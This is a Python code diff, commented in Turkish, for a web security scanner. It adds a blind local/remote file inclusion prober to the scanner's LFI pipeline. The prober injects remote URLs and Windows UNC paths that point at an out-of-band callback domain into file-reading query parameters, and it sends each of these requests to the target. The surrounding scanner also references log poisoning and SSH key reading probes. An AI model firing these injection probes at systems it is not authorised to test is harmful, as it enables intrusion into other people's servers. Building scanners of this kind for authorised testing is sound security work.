@@ -289,6 +289,26 @@ class _LFIProberBase(BaseScanner):
                 kw["param"] = p
         return super().report_finding(**kw)
 
+    def _get_oast_domain(self) -> Optional[str]:
+        """Canlı OAST domain (global poller istemci cfg → results). Yoksa None."""
+        try:
+            from websecure.core.oast import get_oast_poller
+            poller = get_oast_poller()
+            if poller:
+                client = getattr(poller, "_client", None)
+                cfg = getattr(client, "cfg", None)
+                domain = getattr(cfg, "root_domain", None) or getattr(cfg, "dns_domain", None)
+                if domain:
+                    return domain
+        except Exception as exc:
+            logger.debug("[LFI OOB] OAST domain çözümü başarısız: %r", exc)
+        return (self.results or {}).get("oast_domain")
+
+    @staticmethod
+    def _oob_host(domain: str) -> str:
+        tok = "".join(random.choices("abcdefghijklmnopqrstuvwxyz0123456789", k=8))
+        return f"{tok}.{domain}"
+
 
 # ===========================================================================
 # 1. LFIDirectoryTraversalProber
@@ -882,11 +902,51 @@ class PHPWrapperProber(_LFIProberBase):
 # ===========================================================================
 # LFIScanner — Orchestrator
 # ===========================================================================
+class LFIRFIOOBProber(_LFIProberBase):
+    """Kör LFI/RFI: dosya-okuyan parametreye bir uzak-URL (RFI) ya da UNC yolu enjekte
+    eder; sunucu getirmeye çalışırsa OOB (DNS/HTTP/SMB) geri çağrısı tetiklenir. Yansıma
+    gerekmez — ``allow_url_include`` açık RFI ve SSRF-üzeri-LFI gibi kör durumları yakalar.
+    Callback'ler finalize'da ``run_oast_verification`` ile "oast" kovasına yazılır. OAST
+    domain YOKKEN sessizce atlanır: görülemeyen kanala körlemesine istek onaylanamaz ve
+    hedefi 3. tarafa sızdırır (cmdi/ssti OOB ile aynı ilke)."""
+    name = "lfi_rfi_oob"
+
+    def run(self, target: str, **kwargs) -> List[Dict]:
+        domain = self._get_oast_domain()
+        if not domain:
+            logger.debug("[LFI OOB] OAST domain yapılandırılmadı — kör RFI/OOB atlandı")
+            return []
+        parsed = urlparse(target)
+        params = parse_qsl(parsed.query, keep_blank_values=True)
+        # Dosya-okuyan aday parametre(ler); yoksa tüm query parametreleri.
+        candidates = [p for p, v in params if _is_lfi_candidate(p, v)] or [p for p, _ in params]
+        sent = 0
+        for pname in candidates:
+            host = self._oob_host(domain)
+            rfi_values = [
+                f"http://{host}/x",
+                f"https://{host}/x",
+                f"//{host}/x",                  # protokol-göreli
+                f"http://{host}/x?",
+                f"\\\\{host}\\x",               # UNC (Windows SMB → DNS/SMB callback)
+            ]
+            for val in rfi_values:
+                test_url = _with_param(target, pname, val)
+                try:
+                    self.session.get(test_url, timeout=8, allow_redirects=False)
+                    sent += 1
+                except Exception as exc:
+                    logger.debug("[LFI OOB] %s: %s", pname, exc)
+        logger.info("[LFI OOB] %d kör RFI/OOB yük gönderildi (domain=%s) — "
+                    "callback'ler finalize'da raporlanır", sent, domain)
+        return []
+
+
 class LFIScanner(_LFIProberBase):
     """
     LFI orchestrator:
     Traversal -> LogPoison -> ProcEnviron -> PHPFilterChain -> SSHKey
-    -> LogPoisoningProber -> PHPWrapperProber
+    -> LogPoisoningProber -> PHPWrapperProber -> RFI/OOB
     """
     name = "lfi"
 
@@ -900,6 +960,7 @@ class LFIScanner(_LFIProberBase):
             LFISSHKeyReader(session=self.session, results=self.results),
             LogPoisoningProber(session=self.session, results=self.results),
             PHPWrapperProber(session=self.session, results=self.results),
+            LFIRFIOOBProber(session=self.session, results=self.results),
         ]
         for prober in probers:
             try:
